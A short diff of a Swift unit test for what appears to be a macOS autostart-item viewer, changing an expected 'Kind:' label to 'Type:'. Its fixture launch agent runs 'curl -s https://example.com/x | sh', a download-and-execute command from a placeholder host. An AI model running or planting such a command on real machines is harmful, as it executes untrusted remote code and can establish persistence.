@@ -268,7 +268,7 @@ final class TriggerTests: TempHomeTestCase {
         let item = Triggers.launchItem(kind: .userAgent, path: path, overrides: ["com.example.updater": false])!
         let lines = DetailText.lines(item.detailFields).components(separatedBy: "\n")
         XCTAssertEqual(lines.first, "Name: com.example.updater")
-        XCTAssertTrue(lines.contains("Kind: Launch Agents for You"))
+        XCTAssertTrue(lines.contains("Type: Launch Agents for You"))
         XCTAssertFalse(lines.contains { $0.hasPrefix("Label:") }, "The label is the name, so it isn't repeated")
         XCTAssertTrue(lines.contains("Program: /bin/sh"))
         XCTAssertTrue(lines.contains("Command: /bin/sh -c curl -s https://example.com/x | sh"))
